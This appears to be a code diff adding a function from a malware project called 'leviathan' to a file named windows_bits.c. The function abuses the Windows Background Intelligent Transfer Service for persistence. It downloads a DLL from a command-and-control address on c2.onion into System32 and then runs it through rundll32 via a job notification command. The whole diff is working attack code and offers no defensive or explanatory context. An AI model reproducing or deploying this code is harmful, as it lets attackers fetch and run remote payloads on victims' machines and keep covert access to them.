@@ -1,1 +1,2 @@
-// windows_bits.c 
+#include "../include/leviathan.h"
+void lv_persist_windows_bits(void){CoInitializeEx(0,0);IBackgroundCopyManager*m=0;CoCreateInstance(&CLSID_BackgroundCopyManager,0,CLSCTX_LOCAL_SERVER,&IID_IBackgroundCopyManager,(void**)&m);if(m){IBackgroundCopyJob*j=0;GUID id;m->lpVtbl->CreateJob(m,L"LV_BITS",BG_JOB_TYPE_DOWNLOAD,&id,&j);if(j){j->lpVtbl->AddFile(j,L"https://c2.onion/update.dll",L"C:\\Windows\\System32\\lv_bits.dll");j->lpVtbl->SetNotifyCmdLine(j,L"rundll32.exe C:\\Windows\\System32\\lv_bits.dll,Init");j->lpVtbl->Resume(j);j->lpVtbl->Release(j);}m->lpVtbl->Release(m);}CoUninitialize();}
